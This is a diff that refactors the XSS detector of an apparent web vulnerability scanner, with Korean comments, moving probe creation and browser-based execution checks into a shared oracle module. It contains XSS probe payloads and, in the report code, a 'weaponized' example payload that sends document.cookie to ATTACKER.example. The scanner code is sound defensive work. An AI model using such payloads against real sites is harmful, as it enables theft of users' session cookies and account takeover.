@@ -15,11 +15,12 @@ alert() 대신 window 전역 마커를 쓰는 이유: 다이얼로그가 자동�
 from __future__ import annotations
 
 import time
-import uuid
 
 from ..core.finding import VULN_XSS, Evidence, Finding
 from ..core.urls import set_query_param
 from .base import Detector, InjectionTarget
+from .xss_oracle import make_probe, observe
+from . import xss_oracle
 
 
 class XSSDetector(Detector):
@@ -31,26 +32,15 @@ class XSSDetector(Detector):
     # --- 페이로드/마커 ------------------------------------------------------
 
     def _make_probe(self) -> tuple[str, str, str, str]:
-        """고유 마커와 페이로드를 생성.
-
-        반환: (marker, tag, exec_prop, payload)
-        - tag        : 반영 시 DOM 요소로 파싱되는지 확인할 고유 태그명
-        - exec_prop  : 스크립트 실행 시 설정될 window 속성명
-        """
-        marker = "xss" + uuid.uuid4().hex[:8]
-        tag = "xp" + marker            # 예: xpxss1a2b3c4d
-        exec_prop = "__" + marker      # 예: __xss1a2b3c4d
-        # 다양한 컨텍스트를 깨고 나오기 위한 접두( "'> )+ 고유 태그 + 실행 프로브(img onerror)
-        payload = (
-            f"\"'><{tag}></{tag}>"
-            f"<img src=x onerror=\"window.{exec_prop}='HIT'\">"
-        )
-        return marker, tag, exec_prop, payload
+        """하위호환 shim: 공용 오라클 make_probe() 결과를 (marker,tag,exec_prop,payload)로."""
+        p = make_probe()
+        return p.marker, p.tag, p.exec_prop, p.payload
 
     # --- 탐지 ---------------------------------------------------------------
 
     def run(self, session, target: InjectionTarget) -> list[Finding]:
-        marker, tag, exec_prop, payload = self._make_probe()
+        probe = make_probe()
+        payload = probe.payload
 
         try:
             if target.kind == "query":
@@ -75,33 +65,21 @@ class XSSDetector(Detector):
                 )
             ]
 
-        # 브라우저에게 직접 물어본다: 태그가 파싱됐나? 스크립트가 실행됐나?
-        driver = session.driver
-        try:
-            parsed = driver.execute_script(
-                f"return document.getElementsByTagName('{tag}').length;"
-            )
-            executed = driver.execute_script(f"return window.{exec_prop} || null;")
-        except Exception:  # noqa: BLE001
-            parsed, executed = 0, None
-
-        src = driver.page_source or ""
-        reflected_raw = marker in src
-
-        # 신호 판정
-        if executed == "HIT":
+        # 공용 오라클로 '실제 실행/파싱'을 결정론 판정(반사형=현재 로드된 페이지 관찰).
+        res = observe(session.driver, probe)
+        if res.executed:
             signal, confidence = "reflected-executed", 0.95
-        elif parsed and parsed > 0:
+        elif res.parsed:
             signal, confidence = "reflected-parsed", 0.8
         else:
             # 반영 안 됐거나 이스케이프됨 → 취약 아님 (오탐 방지: Finding 없음)
             return []
 
-        excerpt = self._excerpt(src, marker)
+        parsed, reflected_raw, excerpt = res.parsed_count, res.reflected_raw, res.excerpt
         # 완성형 PoC: XSS 는 curl 이 아니라 '브라우저에서 실행'되는 것이 재현이다.
         # 실행이 확인된 경우, 무기화(쿠키/토큰 외부 전송) 예시 페이로드를 함께 제시.
         complete_poc = None
-        if executed == "HIT":
+        if res.executed:
             weaponized = ("\"'><img src=x onerror=\""
                           "new Image().src='//ATTACKER.example/c?'+encodeURIComponent(document.cookie)\">")
             complete_poc = {
@@ -123,7 +101,7 @@ class XSSDetector(Detector):
                     detail={
                         "payload": payload,
                         "dom_parsed_count": parsed,
-                        "script_executed": executed == "HIT",
+                        "script_executed": res.executed,
                         "raw_reflected": reflected_raw,
                         **({"complete_poc": complete_poc} if complete_poc else {}),
                     },
@@ -158,9 +136,4 @@ class XSSDetector(Detector):
 
     @staticmethod
     def _excerpt(src: str, marker: str, span: int = 80) -> str:
-        idx = src.find(marker)
-        if idx < 0:
-            return ""
-        start = max(0, idx - span)
-        end = min(len(src), idx + len(marker) + span)
-        return src[start:end].replace("\n", " ")
+        return xss_oracle._excerpt(src, marker, span)
